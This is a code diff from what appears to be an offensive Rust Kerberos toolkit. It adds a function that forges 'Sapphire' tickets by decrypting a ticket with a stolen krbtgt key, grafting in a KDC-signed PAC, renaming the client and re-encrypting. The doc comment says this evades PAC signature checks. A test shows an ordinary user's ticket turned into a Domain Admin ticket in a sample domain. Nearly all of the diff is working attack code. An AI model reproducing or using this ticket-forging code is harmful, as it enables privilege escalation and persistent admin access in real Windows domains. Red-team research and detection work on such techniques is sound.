@@ -463,6 +463,215 @@ pub fn forge_diamond_ticket(
     Ok(der::encode_application(1, &ticket_seq))
 }
 
+/// Forges a Sapphire Kerberos ticket by grafting an authentic, unmodified KDC-signed PAC buffer
+/// directly into the decrypted `EncTicketPart` of a base ticket.
+///
+/// Bypasses strict PAC validation (such as KB5008380 signature requirements) because the PAC
+/// payload and its original KDC signatures remain completely unaltered.
+pub fn forge_sapphire_ticket(
+    base_ticket_der: &[u8],
+    krbtgt_key: &[u8],
+    krbtgt_etype: i32,
+    authentic_pac_bytes: &[u8],
+    new_cname: Option<&str>,
+) -> Result<Vec<u8>, CoreError> {
+    if authentic_pac_bytes.is_empty() {
+        return Err(CoreError::ProtocolError("Authentic PAC cannot be empty".into()));
+    }
+
+    // 1. Unpack outer Ticket ([APPLICATION 1] SEQUENCE)
+    let (app_tag, app_val, _) = der::decode_tlv(base_ticket_der)?;
+    if app_tag != 0x61 {
+        return Err(CoreError::ProtocolError(format!(
+            "Expected Kerberos Ticket [APPLICATION 1] (0x61), got {:#x}",
+            app_tag
+        )));
+    }
+    let (_, ticket_body, _) = der::decode_tlv(app_val)?;
+
+    let mut rem = ticket_body;
+    let mut realm_tlv = None;
+    let mut sname_tlv = None;
+    let mut enc_part_tlv = None;
+
+    while !rem.is_empty() {
+        let (tag, _val, next) = der::decode_tlv(rem)?;
+        let tlv_slice = &rem[..rem.len() - next.len()];
+        rem = next;
+        match tag & 0x1F {
+            1 => realm_tlv = Some(tlv_slice.to_vec()),
+            2 => sname_tlv = Some(tlv_slice.to_vec()),
+            3 => enc_part_tlv = Some(tlv_slice.to_vec()),
+            _ => {}
+        }
+    }
+
+    let _ = enc_part_tlv.ok_or_else(|| {
+        CoreError::ProtocolError("Missing enc-part [3] in base Ticket".into())
+    })?;
+
+    // 2. Parse (etype, kvno, cipher) from enc-part
+    let (_etype, kvno, cipher) = crate::pac::parse_ticket_enc_part(base_ticket_der)?;
+
+    // 3. Decrypt enc-part with krbtgt_key (Key Usage 2 KU_TICKET)
+    let plaintext_enc_part = match krbtgt_etype {
+        23 => {
+            let k16: [u8; 16] = krbtgt_key.try_into().map_err(|_| {
+                CoreError::ProtocolError("RC4 key must be 16 bytes (NT hash)".into())
+            })?;
+            crate::crypto::rc4_hmac_decrypt(&k16, 2, &cipher)?
+        }
+        17 => {
+            let k16: [u8; 16] = krbtgt_key.try_into().map_err(|_| {
+                CoreError::ProtocolError("AES-128 key must be 16 bytes".into())
+            })?;
+            crate::crypto::aes128_cts_hmac_sha1_96_decrypt(&k16, 2, &cipher)?
+        }
+        18 => {
+            let k32: [u8; 32] = krbtgt_key.try_into().map_err(|_| {
+                CoreError::ProtocolError("AES-256 key must be 32 bytes".into())
+            })?;
+            crate::crypto::aes256_cts_hmac_sha1_96_decrypt(&k32, 2, &cipher)?
+        }
+        other => {
+            return Err(CoreError::ProtocolError(format!(
+                "Unsupported krbtgt encryption type: {}",
+                other
+            )));
+        }
+    };
+
+    // 4. Parse EncTicketPart ([APPLICATION 3] SEQUENCE)
+    let (enc_app_tag, enc_app_val, _) = der::decode_tlv(&plaintext_enc_part)?;
+    let enc_body = if enc_app_tag == 0x63 {
+        let (_, body, _) = der::decode_tlv(enc_app_val)?;
+        body
+    } else {
+        enc_app_val
+    };
+
+    let mut enc_rem = enc_body;
+    let mut flags_tlv = None;
+    let mut key_tlv = None;
+    let mut crealm_tlv = None;
+    let mut cname_tlv = None;
+    let mut transited_tlv = None;
+    let mut authtime_tlv = None;
+    let mut starttime_tlv = None;
+    let mut endtime_tlv = None;
+    let mut renew_till_tlv = None;
+    let mut caddr_tlv = None;
+
+    while !enc_rem.is_empty() {
+        let (tag, _val, next) = der::decode_tlv(enc_rem)?;
+        let tlv_slice = &enc_rem[..enc_rem.len() - next.len()];
+        enc_rem = next;
+        match tag & 0x1F {
+            0 => flags_tlv = Some(tlv_slice.to_vec()),
+            1 => key_tlv = Some(tlv_slice.to_vec()),
+            2 => crealm_tlv = Some(tlv_slice.to_vec()),
+            3 => cname_tlv = Some(tlv_slice.to_vec()),
+            4 => transited_tlv = Some(tlv_slice.to_vec()),
+            5 => authtime_tlv = Some(tlv_slice.to_vec()),
+            6 => starttime_tlv = Some(tlv_slice.to_vec()),
+            7 => endtime_tlv = Some(tlv_slice.to_vec()),
+            8 => renew_till_tlv = Some(tlv_slice.to_vec()),
+            9 => caddr_tlv = Some(tlv_slice.to_vec()),
+            _ => {}
+        }
+    }
+
+    // Replace cname if requested
+    let final_cname = if let Some(target_user) = new_cname {
+        let name_type = der::encode_context_explicit(0, &der::encode_integer(1)); // NT-PRINCIPAL
+        let name_string = der::encode_sequence(&[der::encode_general_string(target_user)]);
+        let name_strings = der::encode_context_explicit(1, &name_string);
+        let princ_seq = der::encode_sequence(&[name_type, name_strings]);
+        Some(der::encode_context_explicit(3, &princ_seq))
+    } else {
+        cname_tlv
+    };
+
+    // 5. Wrap authentic PAC bytes into AD-IF-RELEVANT (1) -> AD-WIN2K-PAC (128)
+    let pac_auth_element = der::encode_sequence(&[
+        der::encode_context_explicit(0, &der::encode_integer(128)),
+        der::encode_context_explicit(1, &der::encode_octet_string(authentic_pac_bytes)),
+    ]);
+    let if_relevant_seq = der::encode_sequence(&[pac_auth_element]);
+    let if_relevant_auth = der::encode_sequence(&[
+        der::encode_context_explicit(0, &der::encode_integer(1)),
+        der::encode_context_explicit(1, &der::encode_octet_string(&if_relevant_seq)),
+    ]);
+    let updated_authorization_data = der::encode_sequence(&[if_relevant_auth]);
+
+    // 6. Re-assemble EncTicketPart ([APPLICATION 3])
+    let mut enc_seq_elements = Vec::new();
+    if let Some(f) = flags_tlv { enc_seq_elements.push(f); }
+    if let Some(k) = key_tlv { enc_seq_elements.push(k); }
+    if let Some(r) = crealm_tlv { enc_seq_elements.push(r); }
+    if let Some(c) = final_cname { enc_seq_elements.push(c); }
+    if let Some(t) = transited_tlv { enc_seq_elements.push(t); }
+    if let Some(a) = authtime_tlv { enc_seq_elements.push(a); }
+    if let Some(s) = starttime_tlv { enc_seq_elements.push(s); }
+    if let Some(e) = endtime_tlv { enc_seq_elements.push(e); }
+    if let Some(rn) = renew_till_tlv { enc_seq_elements.push(rn); }
+    if let Some(ca) = caddr_tlv { enc_seq_elements.push(ca); }
+
+    let auth_data_elem = der::encode_context_explicit(10, &updated_authorization_data);
+    enc_seq_elements.push(auth_data_elem);
+
+    let enc_seq = der::encode_sequence(&enc_seq_elements);
+    let enc_ticket_part_app = der::encode_application(3, &enc_seq);
+
+    // 7. Re-encrypt with krbtgt_key (Key Usage 2 KU_TICKET)
+    let new_ciphertext = match krbtgt_etype {
+        23 => {
+            let k16: [u8; 16] = krbtgt_key.try_into().map_err(|_| {
+                CoreError::ProtocolError("RC4 key must be 16 bytes (NT hash)".into())
+            })?;
+            let conf8 = [0x53, 0x61, 0x70, 0x70, 0x68, 0x69, 0x72, 0x65]; // "Sapphire"
+            crate::crypto::rc4_hmac_encrypt(&k16, 2, &enc_ticket_part_app, &conf8)
+        }
+        17 => {
+            let k16: [u8; 16] = krbtgt_key.try_into().map_err(|_| {
+                CoreError::ProtocolError("AES-128 key must be 16 bytes".into())
+            })?;
+            let conf16 = [0x53; 16];
+            crate::crypto::aes128_cts_hmac_sha1_96_encrypt(&k16, 2, &enc_ticket_part_app, &conf16)?
+        }
+        18 => {
+            let k32: [u8; 32] = krbtgt_key.try_into().map_err(|_| {
+                CoreError::ProtocolError("AES-256 key must be 32 bytes".into())
+            })?;
+            let conf16 = [0x53; 16];
+            crate::crypto::aes256_cts_hmac_sha1_96_encrypt(&k32, 2, &enc_ticket_part_app, &conf16)?
+        }
+        other => {
+            return Err(CoreError::ProtocolError(format!(
+                "Unsupported encryption type: {}",
+                other
+            )));
+        }
+    };
+
+    // 8. Re-build Ticket ([APPLICATION 1])
+    let kvno_val = kvno.unwrap_or(2);
+    let new_enc_part_seq = der::encode_sequence(&[
+        der::encode_context_explicit(0, &der::encode_integer(krbtgt_etype as i64)),
+        der::encode_context_explicit(1, &der::encode_integer(kvno_val as i64)),
+        der::encode_context_explicit(2, &der::encode_octet_string(&new_ciphertext)),
+    ]);
+
+    let mut ticket_elements = Vec::new();
+    ticket_elements.push(der::encode_context_explicit(0, &der::encode_integer(5)));
+    if let Some(r) = realm_tlv { ticket_elements.push(r); }
+    if let Some(s) = sname_tlv { ticket_elements.push(s); }
+    ticket_elements.push(der::encode_context_explicit(3, &new_enc_part_seq));
+
+    let ticket_seq = der::encode_sequence(&ticket_elements);
+    Ok(der::encode_application(1, &ticket_seq))
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -576,5 +785,63 @@ mod tests {
         assert!(diamond_logon.is_enterprise_admin());
         assert!(diamond_logon.group_rids.iter().any(|(r, _)| *r == 512));
         assert!(diamond_logon.group_rids.iter().any(|(r, _)| *r == 519));
+    }
+
+    #[test]
+    fn test_forge_sapphire_ticket_roundtrip() {
+        let domain_sid = RpcSid::parse("S-1-5-21-999999-888888-777777").unwrap();
+        let krbtgt_key = [0x55u8; 32]; // AES-256
+
+        // 1. Forge low-privileged base ticket for alice (RID 1001)
+        let base_opts = TicketOptions {
+            domain: "CONTOSO.LOCAL".to_string(),
+            username: "alice".to_string(),
+            domain_sid: domain_sid.clone(),
+            user_rid: 1001,
+            group_rids: vec![513],
+            spn: vec!["krbtgt".to_string(), "CONTOSO.LOCAL".to_string()],
+            key: krbtgt_key.to_vec(),
+            etype: 18,
+            duration_hours: 10,
+        };
+        let base_ccache = forge_ticket(&base_opts).unwrap();
+        let base_ticket_der = &base_ccache.credentials[0].ticket;
+
+        // 2. Prepare an authentic PAC for Domain Admin "da_admin" (RID 500)
+        let mut authentic_pac = build_golden_pac(
+            "CONTOSO.LOCAL",
+            "da_admin",
+            &domain_sid,
+            500,
+            &[512, 513, 519],
+            1_700_000_000,
+        );
+        authentic_pac
+            .sign_pac(&krbtgt_key, 18, &krbtgt_key, 18)
+            .unwrap();
+        let authentic_pac_bytes = authentic_pac.build();
+
+        // 3. Transplant authentic PAC into Sapphire ticket
+        let sapphire_ticket_der = forge_sapphire_ticket(
+            base_ticket_der,
+            &krbtgt_key,
+            18,
+            &authentic_pac_bytes,
+            Some("da_admin"),
+        )
+        .unwrap();
+
+        // 4. Verify Sapphire ticket decrypts cleanly and holds authentic PAC
+        let (_, _, sapphire_cipher) =
+            crate::pac::parse_ticket_enc_part(&sapphire_ticket_der).unwrap();
+        let sapphire_pac =
+            crate::pac::extract_pac_from_ticket(&sapphire_cipher, 18, &krbtgt_key).unwrap();
+        let sapphire_logon = sapphire_pac.get_logon_info().unwrap();
+
+        assert_eq!(sapphire_logon.user_id, 500);
+        assert_eq!(sapphire_logon.effective_name, "da_admin");
+        assert!(sapphire_logon.is_domain_admin());
+        assert!(sapphire_logon.is_enterprise_admin());
+        assert_eq!(sapphire_pac.build(), authentic_pac_bytes);
     }
 }
